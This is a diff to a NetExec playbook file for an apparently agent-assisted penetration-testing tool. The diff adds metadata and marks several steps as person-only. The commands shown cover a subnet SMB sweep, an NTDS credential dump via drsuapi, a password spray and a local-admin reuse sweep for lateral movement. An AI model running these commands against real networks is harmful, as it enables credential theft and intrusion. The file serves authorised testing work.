@@ -1,6 +1,8 @@
 ---
-name: "NetExec (nxc) Playbook"
-description: "NetExec (CrackMapExec successor) — unified SMB/LDAP/MSSQL/WinRM/RDP/SSH/FTP/VNC protocol auth + post-auth modules. 200+ modules incl. BloodHound auto-ingest, ESC1-15 scanning, PrintNightmare, LDAP relay."
+name: NetExec for Windows networks
+description: Shows how to use NetExec (nxc) to check access, enumerate and run modules over SMB, LDAP, WinRM and MSSQL. Use when you hold credentials to test at scale.
+category: Active Directory
+keywords: [CrackMapExec, RDP, SSH, FTP, VNC, BloodHound, ESC1, PrintNightmare, Active Directory]
 triggers:
   - "port:445"
   - "port:5985"
@@ -10,7 +12,7 @@ version: "1.0.0"
 
 > Ported from Decepticon v2.2.2 (BitterSecurity, Apache-2.0) and modified for Oddjob. See LICENSE-THIRD-PARTY. Commands here are run by the operator from an authorised testing host: Ghosts run only their own task kinds. Record results in Oddjob (add_finding, add_logbook_entry). Stay inside scope and the rules of engagement.
 
-# NetExec (`nxc`) Playbook
+# NetExec for Windows networks
 
 **NetExec** is the actively-maintained fork of CrackMapExec (archived
 2023). One CLI, 8+ protocols, 200+ modules. The Swiss-army knife of
@@ -24,6 +26,8 @@ git clone https://github.com/Pennyw0rth/NetExec && cd NetExec && pipx install .
 ```
 
 ## 2. Protocol auth sweep
+
+PERSON ONLY: this step is done by a person, and only where the engagement's rules explicitly allow it. The agent never runs it.
 ```bash
 # Test creds across a subnet — single SMB null bind sweep
 nxc smb 10.0.0.0/24
@@ -84,6 +88,8 @@ nxc smb $DC -u administrator -p $PW --ntds drsuapi
 ```
 
 ### 3.7 Password spray (with lockout protection)
+
+PERSON ONLY: this step is done by a person, and only where the engagement's rules explicitly allow it. The agent never runs it.
 ```bash
 nxc smb $DC --users users.txt -p 'Spring2024!' --threads 1 --jitter 30
 ```
@@ -118,6 +124,7 @@ nxc default (smb) > creds
 
 ## 6. PoC framing
 ```bash
+# PERSON ONLY: this step is done by a person, and only where the engagement's rules explicitly allow it. The agent never runs it.
 # Confirm sweep — find local-admin reuse
 nxc smb 10.0.0.0/24 -u alice -p $PW --local-auth | grep '(Pwn3d!)'
 # Each (Pwn3d!) = local admin = lateral pivot target
